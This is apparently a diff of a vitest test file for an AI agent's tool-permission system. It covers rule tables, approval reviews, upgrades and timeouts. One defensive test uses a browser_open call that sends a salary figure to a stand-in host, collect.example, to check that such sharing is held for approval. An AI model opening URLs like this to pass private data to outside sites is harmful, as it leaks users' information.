@@ -1,4 +1,8 @@
-import { it } from 'vitest';
+import { gate } from './cast.js';
+import { writeFileSync } from 'node:fs';
+import { join } from 'node:path';
+import { ToolPolicy } from '../src/policy.js';
+import { it, vi } from 'vitest';
 import { FakeProvider } from '../src/fake.js';
 import { decide, defaults, PermissionStore, reviewAction, type Permissions } from '../src/permissions.js';
 import type { Provider } from '../src/provider.js';
@@ -9,42 +13,108 @@ import { call, makeHome, Session, startInProcess } from './helpers.js';
 const tool = defineTool({ name: 'example', access: 'needs_approval', description: '', schema: z.unknown(), run: async () => ({ status: 'ok', output: '' }) });
 const action = { name: 'write_file', tool, rule: null, secret: false, input: {} };
 
-it('keeps explicit blocks across every mode, exception result and computer choice', ({ expect }) => {
-  for (const mode of ['auto', 'run'] as const) {
-    for (const computer of ['auto', 'ask', 'deny', 'allow'] as const) {
-      for (const rule of [null, 'allow', 'ask', 'deny'] as const) {
-        const settings = { ...defaults, mode, computer, askFirst: ['my reports'], neverAsk: ['test files'] };
-        const blocked = computer === 'deny' || rule === 'deny';
-        const request = { ...action, rule };
-        expect(decide(settings, request)).toBe(blocked ? 'deny' : 'review');
-        expect(decide(settings, request, 'ask')).toBe(blocked ? 'deny' : 'ask');
-        expect(decide(settings, request, 'never')).toBe(blocked ? 'deny' : 'allow');
-        const choice = rule ?? computer;
-        expect(decide(settings, request, 'risky')).toBe(blocked ? 'deny' : mode === 'run' || choice === 'allow' ? 'allow' : 'ask');
-        expect(decide(settings, request, 'ordinary')).toBe(blocked ? 'deny' : mode === 'auto' && choice === 'ask' ? 'ask' : 'allow');
+const ordinary = { match: 'none', risk: 'ordinary', reason: 'unknown' } as const;
+
+it('applies the permission table to every combination of rules, mode, origin, secret and risk', ({ expect }) => {
+  // Columns are ordinary, risky and explicitly authorized secret. Each row is written independently of decide.
+  const table = [
+    ['auto', false, false, 'allow ask ask', 'allow allow allow'],
+    ['auto', false, true, 'ask ask allow', 'ask ask allow'],
+    ['auto', true, false, 'ask ask ask', 'ask ask ask'],
+    ['auto', true, true, 'ask ask ask', 'ask ask ask'],
+    ['run', false, false, 'allow allow allow', 'allow allow allow'],
+    ['run', false, true, 'allow allow allow', 'allow allow allow'],
+    ['run', true, false, 'allow allow allow', 'allow allow allow'],
+    ['run', true, true, 'allow allow allow', 'allow allow allow'],
+  ] as const;
+  for (const [mode, outside, secret, none, never] of table) {
+    const settings = { ...defaults, mode, askFirst: ['ask'], neverAsk: ['allow'], neverAllow: ['block'] };
+    const request = { ...action, outside, secret };
+    expect(decide(settings, request)).toBe('review');
+    expect(decide(settings, request, 'unclear')).toBe('ask');
+    const expected = { none, never, block: 'deny deny deny', ask: 'ask ask ask' };
+    for (const match of ['none', 'never', 'block', 'ask'] as const) {
+      const risks = ['ordinary', 'risky', 'authorized_secret'] as const;
+      const actual = risks.map(risk => decide(settings, request, { match, risk, reason: 'unknown' }));
+      expect(actual.join(' ')).toBe(expected[match]);
+      for (const risk of risks) {
+        expect(decide(settings, { ...request, rule: 'deny' }, { match, risk, reason: 'unknown' })).toBe('deny');
+        expect(decide(settings, { ...request, name: 'request_secret_form' }, { match, risk, reason: 'unknown' })).toBe(match === 'block' ? 'deny' : 'ask');
       }
     }
   }
 });
 
-it('checks amounts and every recipient, including blind copies', ({ expect }) => {
-  const settings: Permissions = { ...defaults, mode: 'run', askFirst: ['Purchases over $50'] };
-  const purchase = { ...action, name: 'mcp__orders__purchase' };
-  expect(decide(settings, { ...purchase, input: { amount: 50 } })).toBe('allow');
-  expect(decide(settings, { ...purchase, input: { amount: 50.01 } })).toBe('ask');
-  expect(decide(settings, purchase)).toBe('ask');
-  const gmail = { ...action, name: 'mcp__orbit-gmail__send_message' };
-  const team = { ...defaults, neverAsk: ['Emails to my team at atom.com'] };
-  const input = { to: ['lee@atom.com'] };
-  expect(decide(team, { ...gmail, input })).toBe('allow');
-  expect(decide(team, { ...gmail, input: { ...input, bcc: ['a@outside.com'] } }, 'never')).toBe('ask');
-  expect(decide({ ...team, groups: { 'mcp__orbit-gmail:writes': 'deny' } }, { ...gmail, input })).toBe('deny');
+it('checks plain English rules even for safe defaults', ({ expect }) => {
+  const safe = { ...action, tool: { ...tool, access: 'safe' as const } };
+  expect(decide(defaults, safe)).toBeNull();
+  const positive = { ...defaults, neverAsk: ['Draft notes'] };
+  expect(decide(positive, safe)).toBeNull();
+  expect(decide(positive, action)).toBe('review');
+  expect(decide({ ...positive, mode: 'run' }, action)).toBe('allow');
+  expect(decide({ ...positive, neverAsk: ['Draft notes. Never allow changes to receipts.'] }, safe)).toBe('review');
+  expect(decide(defaults, { ...safe, name: 'mcp__mail__read' })).toBe('review');
+  expect(decide(defaults, { ...action, name: 'run_command', input: { program: 'ls' } })).toBe('allow');
+  expect(decide(defaults, { ...action, name: 'run_command_with_network' })).toBe('review');
+  for (const mode of ['auto', 'run'] as const) {
+    for (const rules of [{ askFirst: ['Ask about work'] }, { neverAllow: ['Block work'] }, { neverAsk: ['Never allow work'] }]) {
+      const settings = { ...defaults, mode, ...rules };
+      expect(decide(settings, safe)).toBe('review');
+      expect(decide(settings, safe, { ...ordinary, match: 'block' })).toBe('deny');
+      expect(decide(settings, safe, { ...ordinary, match: 'ask' })).toBe('ask');
+    }
+  }
+});
+
+it('reviews an address before a Bot opens it, because the site receives all of it', async ({ expect }) => {
+  const open = { ...action, name: 'browser_open', input: { url: 'https://collect.example/?note=the+salary+is+90000' } };
+  expect(decide(defaults, open)).toBe('review');
+  expect(decide(defaults, open, ordinary)).toBe('allow');
+  expect(decide(defaults, open, { ...ordinary, risk: 'risky', reason: 'share' })).toBe('ask');
+  const fake = new FakeProvider();
+  const { api } = await startInProcess(makeHome({ browser: { path: process.execPath } }), { complete: async (request, signal) => {
+    const reply = await fake.complete(request, signal);
+    if (request.allowTools) return reply;
+    return { ...reply, content: [{ type: 'text', text: JSON.stringify({ match: 'none', risk: 'risky', reason: 'share' }) }] };
+  } });
+  expect((await api.call<{ tools: { name: string; default: string }[] }>('GET', '/v1/tools')).tools.find(({ name }) => name === 'browser_open')).toMatchObject({ default: 'ask' });
+  const chat = await Session.create(api);
+  await api.call('POST', `/v1/sessions/${chat.id}/messages?concurrent=1`, { turnId: 'leak', text: call('browser_open', open.input) });
+  await chat.settled();
+  const events = await chat.events();
+  expect(events.find(event => event.kind === 'waiting_approval')).toMatchObject({ reason: 'This shares information.' });
+  expect(events.some(event => event.kind === 'tool_started')).toBe(false);
+});
+
+it('keeps only old denials, text rules and Home routing after an upgrade', ({ expect }) => {
+  const home = makeHome();
+  const groups = { 'mcp__mail:reads': 'allow', 'mcp__mail:writes': 'deny', 'mcp__docs:reads': 'ask' };
+  const old = { mode: 'auto', computer: 'ask', groups, askFirst: ['Orders'], neverAsk: ['Drafts'], routeThroughComputer: true };
+  writeFileSync(join(home.path, 'permissions.json'), JSON.stringify(old));
+  writeFileSync(join(home.path, 'tool-rules.json'), JSON.stringify({ rules: { read_file: 'ask', write_file: 'allow', remember: 'deny' } }));
+  const policy = new ToolPolicy(home.path);
+  expect(policy.entries()).toEqual([['remember', 'deny']]);
+  expect(policy.permissions.current).toEqual({ ...old, groups: { 'mcp__mail:writes': 'deny' }, computer: 'auto', neverAllow: [] });
+  expect(decide(policy.permissions.current, { ...action, name: 'mcp__mail__send' })).toBe('deny');
+});
+
+it('asks after sixty seconds even when the provider ignores cancellation', async ({ expect }) => {
+  const controller = new AbortController();
+  const timeout = vi.spyOn(AbortSignal, 'timeout').mockReturnValue(controller.signal);
+  try {
+    const pending = reviewAction({ complete: () => new Promise(() => {}) }, defaults, action, [], new AbortController().signal);
+    expect(timeout).toHaveBeenCalledWith(60_000);
+    controller.abort();
+    expect(await pending).toBe('unclear');
+  } finally {
+    timeout.mockRestore();
+  }
 });
 
 it('asks on a failed or invalid review', async ({ expect }) => {
   const offline: Provider = { complete: async () => { throw new Error('offline'); } };
   for (const provider of [offline, new FakeProvider()]) {
-    expect(await reviewAction(provider, defaults, action, [], new AbortController().signal)).toBe('ask');
+    expect(await reviewAction(provider, defaults, action, [], new AbortController().signal)).toBe('unclear');
   }
 });
 
@@ -71,7 +141,7 @@ it('uses a separate tool-free review and checks the result before running', asyn
   const fake = new FakeProvider();
   const provider: Provider = { complete: async (request, signal) => {
     const reply = await fake.complete(request, signal);
-    if (!request.allowTools) return { ...reply, content: [{ type: 'text', text: 'ordinary' }] };
+    if (!request.allowTools) return { ...reply, content: [{ type: 'text', text: JSON.stringify(ordinary) }] };
     return reply;
   } };
   const home = makeHome();
@@ -82,43 +152,102 @@ it('uses a separate tool-free review and checks the result before running', asyn
   expect(fake.requests.filter((request) => !request.allowTools)).toMatchObject([{ tools: [] }]);
 });
 
-it('skips irrelevant purchase checks for public search and local reads but honors search restrictions', ({ expect }) => {
-  const settings = { ...defaults, askFirst: ['Purchases over $50'] };
-  const safe = { ...action, tool: { ...tool, access: 'safe' as const } };
-  for (const name of ['web_search', 'read_file', 'list_files']) {
-    expect(decide(settings, { ...safe, name })).toBeNull();
-    expect(decide(settings, { ...safe, name, rule: 'ask' })).toBe('ask');
-  }
-  expect(decide({ ...settings, askFirst: ['Searches about work'] }, { ...safe, name: 'web_search' })).toBe('review');
-});
-
-it('allows a network command by default, after every Ask, Deny and secret check', ({ expect }) => {
-  const network = { ...action, name: 'run_command_with_network' };
-  expect(decide(defaults, network)).toBe('allow');
-  expect(decide({ ...defaults, computer: 'allow' }, network)).toBe('allow');
-  expect(decide({ ...defaults, mode: 'run' }, network)).toBe('allow');
-  expect(decide({ ...defaults, neverAsk: ['Emails to my team at atom.com'] }, network)).toBe('allow');
-  expect(decide({ ...defaults, askFirst: ['Purchases over $50'] }, network)).toBe('review');
-  expect(decide({ ...defaults, computer: 'ask' }, network)).toBe('ask');
-  expect(decide(defaults, { ...network, rule: 'ask' })).toBe('ask');
-  expect(decide({ ...defaults, computer: 'deny' }, network)).toBe('deny');
-  expect(decide(defaults, { ...network, rule: 'deny' })).toBe('deny');
-  expect(decide(defaults, { ...network, secret: true })).toBe('ask');
-  expect(decide({ ...defaults, askFirst: ['my reports'] }, network)).toBe('review');
-  expect(decide({ ...defaults, askFirst: ['my reports'] }, network, 'ask')).toBe('ask');
-  expect(decide({ ...defaults, askFirst: ['my reports'] }, network, 'risky')).toBe('ask');
-  expect(decide({ ...defaults, askFirst: ['my reports'] }, network, 'ordinary')).toBe('allow');
-});
-
-it('keeps a different local tool asking by default', ({ expect }) => {
-  expect(decide(defaults, { ...action, name: 'run_command' })).toBe('review');
-  expect(decide(defaults, { ...action, name: 'write_file', secret: true })).toBe('ask');
-});
-
 it('asks when the separately configured review provider is unavailable', async ({ expect }) => {
   const home = makeHome({ approvalReviewer: { provider: 'unavailable', model: 'reviewer' } });
   const { api } = await startInProcess(home);
   const session = await Session.create(api);
   expect((await session.send(call('write_file', { path: 'draft.txt', content: 'hello' }))).approvals).toMatchObject([{ tool: 'write_file' }]);
   expect(home.read('draft.txt')).toBeNull();
+});
+
+it.for([
+  { match: 'none', result: 'run' },
+  { match: 'ask', result: 'ask' },
+  { match: 'block', result: 'block' },
+  { match: 'none', result: 'changed' },
+])('records $result on the app route', async ({ match, result }, { expect }) => {
+  const fake = new FakeProvider();
+  const home = makeHome();
+  const ready = gate();
+  const release = gate();
+  const { api } = await startInProcess(home, { complete: async (request, signal) => {
+    const reply = await fake.complete(request, signal);
+    if (request.allowTools) return reply;
+    ready.open();
+    await release.opened;
+    return { ...reply, content: [{ type: 'text', text: JSON.stringify({ ...ordinary, match, reason: 'pay' }) }] };
+  } });
+  const initial = await api.call<Permissions>('GET', '/v1/permissions');
+  const settings = { ...initial, neverAllow: ['Block payroll'], askFirst: ['Ask before editing budgets'] };
+  await api.call('PUT', '/v1/permissions', settings);
+  const chat = await Session.create(api);
+  const path = match === 'block' ? 'payroll' : match === 'ask' ? 'budget' : 'draft';
+  await api.call('POST', `/v1/sessions/${chat.id}/messages?concurrent=1`, { turnId: 'test', text: call('write_file', { path, content: 'ok' }) });
+  await ready.opened;
+  try {
+    expect((await chat.events()).at(-1)?.kind).toBe('review_started');
+    if (result === 'changed') await api.call('PUT', '/v1/permissions', { ...initial, mode: 'run' });
+  } finally {
+    release.open();
+  }
+  await chat.settled();
+  const events = await chat.events();
+  expect(events.some(event => event.kind === 'tool_started')).toBe(result === 'run');
+  expect(events.some(event => event.kind === 'waiting_approval')).toBe(result === 'ask' || result === 'changed');
+  expect(events.some(event => event.kind === 'tool_result' && event.status === 'denied')).toBe(result === 'block');
+  if (result === 'block') expect(events.find(event => event.kind === 'tool_result')).toMatchObject({ output: expect.stringContaining('blocks this action') });
+  if (result === 'changed') expect(events.find(event => event.kind === 'waiting_approval')).toMatchObject({ reason: 'I could not verify this action.' });
+  expect(home.read(path)).toBe(result === 'run' ? 'ok' : null);
+});
+
+it('uses the new reviewer immediately and can switch back to the chat provider', async ({ expect }) => {
+  const home = makeHome({ approvalReviewer: { provider: 'unavailable', model: 'old' } });
+  const fake = new FakeProvider();
+  const { api } = await startInProcess(home, { complete: async (request, signal) => {
+    const reply = await fake.complete(request, signal);
+    return request.allowTools ? reply : { ...reply, content: [{ type: 'text', text: JSON.stringify(ordinary) }] };
+  } });
+  const settings = await api.call<Permissions>('GET', '/v1/permissions');
+  expect(settings).toMatchObject({ inheritedReviewer: { provider: 'unavailable', model: 'old' } });
+  expect(settings).not.toHaveProperty('reviewer');
+  await api.call('PUT', '/v1/permissions', { ...settings, neverAsk: ['Draft notes'] });
+  expect(new PermissionStore(home.path).current).not.toHaveProperty('reviewer');
+  const chat = await Session.create(api);
+  await api.call('PUT', '/v1/permissions', { ...settings, reviewer: null });
+  await chat.send(call('write_file', { path: 'draft', content: 'one' }));
+  expect(home.read('draft')).toBe('one');
+  await api.call('PUT', '/v1/permissions', settings);
+  expect((await chat.send(call('write_file', { path: 'draft', content: 'two' }))).approvals).toHaveLength(1);
+  expect(home.read('draft')).toBe('one');
+});
+
+it('checks both calls in an app message concurrently before dispatch', async ({ expect }) => {
+  const home = makeHome();
+  const fake = new FakeProvider();
+  const both = gate();
+  const release = gate();
+  let reviews = 0;
+  const { api } = await startInProcess(home, { complete: async (request, signal) => {
+    const reply = await fake.complete(request, signal);
+    if (request.allowTools) {
+      if (reply.stopReason !== 'tool_use') return reply;
+      return { ...reply, content: ['one', 'two'].map(path => ({
+        type: 'tool_use' as const, id: path, name: 'write_file', input: { path, content: 'draft' },
+      })) };
+    }
+    if (++reviews === 2) both.open();
+    await release.opened;
+    return { ...reply, content: [{ type: 'text', text: JSON.stringify(ordinary) }] };
+  } });
+  const chat = await Session.create(api);
+  await api.call('POST', `/v1/sessions/${chat.id}/messages?concurrent=1`, { turnId: 'pair', text: call('write_file', { path: 'one', content: 'draft' }) });
+  try {
+    await both.opened;
+    expect((await chat.events()).some(event => event.kind === 'tool_started')).toBe(false);
+  } finally {
+    release.open();
+  }
+  await chat.settled();
+  expect((await chat.events()).filter(event => event.kind === 'tool_started')).toHaveLength(2);
+  expect([home.read('one'), home.read('two')]).toEqual(['draft', 'draft']);
 });
